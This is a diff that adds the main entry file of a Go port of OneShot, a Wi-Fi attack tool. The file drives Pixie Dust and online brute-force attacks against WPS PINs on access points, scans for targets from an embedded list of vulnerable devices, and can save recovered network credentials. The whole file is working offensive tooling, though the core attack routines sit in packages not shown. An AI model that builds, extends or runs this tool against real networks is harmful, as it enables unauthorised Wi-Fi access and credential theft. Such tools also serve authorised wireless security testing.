@@ -1,0 +1,221 @@
+// Command oneshot — WPS Pixie Dust / online bruteforce (OneShot ported to Go).
+package main
+
+import (
+	"flag"
+	"fmt"
+	"os"
+	"os/exec"
+	"os/signal"
+	"strings"
+	"syscall"
+
+	assets "GoOneShot/embed"
+	"GoOneShot/internal/attack"
+	"GoOneShot/internal/scanner"
+	"GoOneShot/internal/ui"
+)
+
+func die(msg string) {
+	fmt.Fprintln(os.Stderr, msg)
+	os.Exit(1)
+}
+
+func ifaceUp(iface string, down bool) bool {
+	action := "up"
+	if down {
+		action = "down"
+	}
+	cmd := exec.Command("ip", "link", "set", iface, action)
+	cmd.Stdout = os.Stdout
+	cmd.Stderr = os.Stdout
+	return cmd.Run() == nil
+}
+
+// loadVulnList reads a vuln-list file, or falls back to the embedded default.
+func loadVulnList(path string) []string {
+	if path != "" {
+		if data, err := os.ReadFile(path); err == nil {
+			return strings.Split(strings.TrimRight(string(data), "\n"), "\n")
+		}
+	}
+	return strings.Split(strings.TrimRight(assets.VulnWSC, "\n"), "\n")
+}
+
+type options struct {
+	iface       string
+	bssid       string
+	pin         string
+	pixieDust   bool
+	pixieForce  bool
+	showPixie   bool
+	bruteforce  bool
+	pbc         bool
+	delay       float64
+	write       bool
+	ifaceDown   bool
+	vulnList    string
+	loop        bool
+	reverseScan bool
+	mtkWifi     bool
+	verbose     bool
+}
+
+func parseFlags() *options {
+	o := &options{}
+	fs := flag.NewFlagSet("oneshot", flag.ExitOnError)
+
+	fs.StringVar(&o.iface, "i", "", "Name of the interface to use")
+	fs.StringVar(&o.iface, "interface", "", "Name of the interface to use")
+	fs.StringVar(&o.bssid, "b", "", "BSSID of the target AP")
+	fs.StringVar(&o.bssid, "bssid", "", "BSSID of the target AP")
+	fs.StringVar(&o.pin, "p", "", "Use the specified pin (arbitrary string or 4/8 digit pin)")
+	fs.StringVar(&o.pin, "pin", "", "Use the specified pin (arbitrary string or 4/8 digit pin)")
+	fs.BoolVar(&o.pixieDust, "K", false, "Run Pixie Dust attack")
+	fs.BoolVar(&o.pixieDust, "pixie-dust", false, "Run Pixie Dust attack")
+	fs.BoolVar(&o.pixieForce, "F", false, "Run Pixiewps with --force option")
+	fs.BoolVar(&o.pixieForce, "pixie-force", false, "Run Pixiewps with --force option")
+	fs.BoolVar(&o.showPixie, "X", false, "Always print Pixiewps command")
+	fs.BoolVar(&o.showPixie, "show-pixie-cmd", false, "Always print Pixiewps command")
+	fs.BoolVar(&o.bruteforce, "B", false, "Run online bruteforce attack")
+	fs.BoolVar(&o.bruteforce, "bruteforce", false, "Run online bruteforce attack")
+	fs.BoolVar(&o.pbc, "pbc", false, "Run WPS push button connection")
+	fs.BoolVar(&o.pbc, "push-button-connect", false, "Run WPS push button connection")
+	fs.Float64Var(&o.delay, "d", 0, "Set the delay between pin attempts")
+	fs.Float64Var(&o.delay, "delay", 0, "Set the delay between pin attempts")
+	fs.BoolVar(&o.write, "w", false, "Write credentials to the file on success")
+	fs.BoolVar(&o.write, "write", false, "Write credentials to the file on success")
+	fs.BoolVar(&o.ifaceDown, "iface-down", false, "Down network interface when the work is finished")
+	fs.StringVar(&o.vulnList, "vuln-list", "", "Use custom file with vulnerable devices list")
+	fs.BoolVar(&o.loop, "l", false, "Run in a loop")
+	fs.BoolVar(&o.loop, "loop", false, "Run in a loop")
+	fs.BoolVar(&o.reverseScan, "r", false, "Reverse order of networks in the list")
+	fs.BoolVar(&o.reverseScan, "reverse-scan", false, "Reverse order of networks in the list")
+	fs.BoolVar(&o.mtkWifi, "mtk-wifi", false, "Activate MediaTek Wi-Fi interface driver on startup")
+	fs.BoolVar(&o.verbose, "v", false, "Verbose output")
+	fs.BoolVar(&o.verbose, "verbose", false, "Verbose output")
+
+	fs.Usage = func() { fmt.Fprint(os.Stderr, usageText) }
+	fs.Parse(os.Args[1:])
+	if o.iface == "" {
+		fs.Usage()
+		die("\n[!] Argument -i/--interface is required")
+	}
+	return o
+}
+
+const usageText = `OneShotPin 0.0.2 (Go port) — WPS Pixie Dust / bruteforce
+
+Usage: oneshot -i <wlan0> [arguments]
+
+Required:
+    -i, --interface=<wlan0>  Name of the interface to use
+
+Optional:
+    -b, --bssid=<mac>        BSSID of the target AP
+    -p, --pin=<wps pin>      Use the specified pin (arbitrary string or 4/8 digit pin)
+    -K, --pixie-dust         Run Pixie Dust attack
+    -B, --bruteforce         Run online bruteforce attack
+    --pbc                    Run WPS push button connection
+
+Advanced:
+    -d, --delay=<n>          Delay between pin attempts [0]
+    -w, --write              Write AP credentials to the file on success
+    -F, --pixie-force        Run Pixiewps with --force option (bruteforce full range)
+    -X, --show-pixie-cmd     Always print Pixiewps command
+    --vuln-list=<filename>   Custom file with vulnerable devices list (default: embedded)
+    --iface-down             Down network interface when the work is finished
+    -l, --loop               Run in a loop
+    -r, --reverse-scan       Reverse order of networks in the list
+    --mtk-wifi               Activate MediaTek Wi-Fi interface driver on start/stop
+    -v, --verbose            Verbose output
+`
+
+const wmtWifiPath = "/dev/wmtWifi"
+
+func main() {
+	args := parseFlags()
+
+	if os.Geteuid() != 0 {
+		die("Run it as root")
+	}
+
+	if args.mtkWifi {
+		info, err := os.Stat(wmtWifiPath)
+		if err != nil || info.Mode()&os.ModeCharDevice == 0 {
+			die("Unable to activate MediaTek Wi-Fi interface device (--mtk-wifi): " +
+				"/dev/wmtWifi does not exist or it is not a character device")
+		}
+		os.Chmod(wmtWifiPath, 0o644)
+		os.WriteFile(wmtWifiPath, []byte("1"), 0o644)
+	}
+
+	if !ifaceUp(args.iface, false) {
+		die(fmt.Sprintf("Unable to up interface \"%s\"", args.iface))
+	}
+
+	// Handle Ctrl-C by setting the interrupt flag.
+	sigCh := make(chan os.Signal, 1)
+	signal.Notify(sigCh, syscall.SIGINT)
+	go func() {
+		for range sigCh {
+			attack.SetInterrupted(true)
+		}
+	}()
+
+	bssid := args.bssid
+	for {
+		attack.SetInterrupted(false)
+
+		companion, err := attack.New(args.iface, args.write, args.verbose, bssid)
+		if err != nil {
+			die(err.Error())
+		}
+
+		if args.pbc {
+			companion.SingleConnection("", "", false, true, false, false, false)
+		} else {
+			if bssid == "" {
+				sc := scanner.New(args.iface, loadVulnList(args.vulnList), args.reverseScan)
+				if !args.loop {
+					fmt.Println("[*] BSSID not specified (--bssid) — scanning for available networks")
+				}
+				bssid = sc.PromptNetwork()
+			}
+
+			if bssid != "" {
+				companion.Cleanup()
+				companion, err = attack.New(args.iface, args.write, args.verbose, bssid)
+				if err != nil {
+					die(err.Error())
+				}
+				if args.bruteforce {
+					companion.SmartBruteforce(bssid, args.pin, args.delay)
+				} else {
+					companion.SingleConnection(bssid, args.pin, args.pixieDust, false,
+						args.showPixie, args.pixieForce, false)
+				}
+			}
+		}
+
+		companion.Cleanup()
+
+		if !args.loop {
+			break
+		}
+		if attack.Interrupted() {
+			if strings.ToLower(ui.Readln("\n[?] Exit the script (otherwise continue to AP scan)? [N/y] ")) == "y" {
+				fmt.Println("Aborting…")
+				break
+			}
+		}
+		bssid = ""
+	}
+
+	if args.ifaceDown {
+		ifaceUp(args.iface, true)
+	}
+	if args.mtkWifi {
+		os.WriteFile(wmtWifiPath, []byte("0"), 0o644)
+	}
+}
